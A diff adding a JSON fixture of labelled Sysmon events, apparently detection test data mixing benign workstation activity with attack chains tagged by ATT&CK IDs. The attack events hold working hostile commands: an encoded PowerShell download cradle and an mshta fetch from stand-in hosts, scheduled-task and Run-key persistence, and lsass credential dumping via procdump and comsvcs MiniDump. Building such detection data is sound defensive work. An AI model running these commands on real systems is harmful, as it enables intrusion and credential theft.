@@ -1,0 +1,116 @@
+[
+  {
+    "timestamp": "2026-12-25T08:02:14Z",
+    "host": "WKSTN-FIN-01",
+    "user": "CORP\\aarav.sharma",
+    "source": "sysmon",
+    "event_id": 1,
+    "parent_image": "C:\\Windows\\explorer.exe",
+    "image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "command_line": "\"WINWORD.EXE\" /n \"Q4_Budget.docx\"",
+    "label": "benign"
+  },
+  {
+    "timestamp": "2026-12-25T08:11:40Z",
+    "host": "WKSTN-IT-04",
+    "user": "NT AUTHORITY\\SYSTEM",
+    "source": "sysmon",
+    "event_id": 1,
+    "parent_image": "C:\\Program Files (x86)\\Microsoft Intune Management Extension\\Microsoft.Management.Services.IntuneWindowsAgent.exe",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "command_line": "powershell.exe -ExecutionPolicy Bypass -File C:\\ProgramData\\Intune\\compliance_check.ps1",
+    "label": "benign_fp_candidate"
+  },
+  {
+    "timestamp": "2026-12-25T08:18:05Z",
+    "host": "WKSTN-DEV-02",
+    "user": "CORP\\priya.nair",
+    "source": "sysmon",
+    "event_id": 10,
+    "source_image": "C:\\Windows\\System32\\MsMpEng.exe",
+    "target_image": "C:\\Windows\\System32\\lsass.exe",
+    "granted_access": "0x1010",
+    "label": "benign_fp_candidate"
+  },
+  {
+    "timestamp": "2026-12-25T08:25:19Z",
+    "host": "WKSTN-DEV-02",
+    "user": "CORP\\priya.nair",
+    "source": "sysmon",
+    "event_id": 1,
+    "parent_image": "C:\\Windows\\System32\\cmd.exe",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "command_line": "powershell.exe -Command Get-Service | Select-Object -First 5",
+    "label": "benign"
+  },
+  {
+    "timestamp": "2026-12-25T09:14:22Z",
+    "host": "WKSTN-FIN-01",
+    "user": "CORP\\aarav.sharma",
+    "source": "sysmon",
+    "event_id": 1,
+    "parent_image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "command_line": "powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwBkAG4ALQB1AHAAZABhAHQAZQAtAGMAaABlAGMAawAuAGUAeABhAG0AcABsAGUALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=",
+    "dst_ip": "198.51.100.88",
+    "domain": "cdn-update-check.example",
+    "label": "attack_t1566_t1059"
+  },
+  {
+    "timestamp": "2026-12-25T09:15:08Z",
+    "host": "WKSTN-FIN-01",
+    "user": "CORP\\aarav.sharma",
+    "source": "sysmon",
+    "event_id": 1,
+    "parent_image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "image": "C:\\Windows\\System32\\schtasks.exe",
+    "command_line": "schtasks.exe /create /tn \"OneDriveSyncHelper\" /tr \"powershell.exe -W Hidden -File C:\\Users\\aarav.sharma\\AppData\\Local\\Temp\\sync.ps1\" /sc onlogon /f",
+    "label": "attack_t1053"
+  },
+  {
+    "timestamp": "2026-12-25T09:15:44Z",
+    "host": "WKSTN-FIN-01",
+    "user": "CORP\\aarav.sharma",
+    "source": "sysmon",
+    "event_id": 13,
+    "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "target_object": "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\AudioDriverUpdate",
+    "details": "C:\\Users\\Public\\updater.exe",
+    "label": "attack_t1547"
+  },
+  {
+    "timestamp": "2026-12-25T09:17:12Z",
+    "host": "WKSTN-FIN-01",
+    "user": "CORP\\aarav.sharma",
+    "source": "sysmon",
+    "event_id": 10,
+    "source_image": "C:\\Users\\Public\\procdump64.exe",
+    "target_image": "C:\\Windows\\System32\\lsass.exe",
+    "granted_access": "0x1FFFFF",
+    "label": "attack_t1003"
+  },
+  {
+    "timestamp": "2026-12-25T09:17:35Z",
+    "host": "WKSTN-FIN-01",
+    "user": "CORP\\aarav.sharma",
+    "source": "sysmon",
+    "event_id": 1,
+    "parent_image": "C:\\Windows\\System32\\cmd.exe",
+    "image": "C:\\Windows\\System32\\rundll32.exe",
+    "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 648 C:\\Users\\Public\\lsass.dmp full",
+    "label": "attack_t1003"
+  },
+  {
+    "timestamp": "2026-12-25T10:04:11Z",
+    "host": "WKSTN-HR-03",
+    "user": "CORP\\meera.kulkarni",
+    "source": "sysmon",
+    "event_id": 1,
+    "parent_image": "C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE",
+    "image": "C:\\Windows\\System32\\mshta.exe",
+    "command_line": "mshta.exe http://invoice-secure-portal.example/doc.hta",
+    "dst_ip": "192.0.2.77",
+    "domain": "invoice-secure-portal.example",
+    "label": "attack_t1566"
+  }
+]
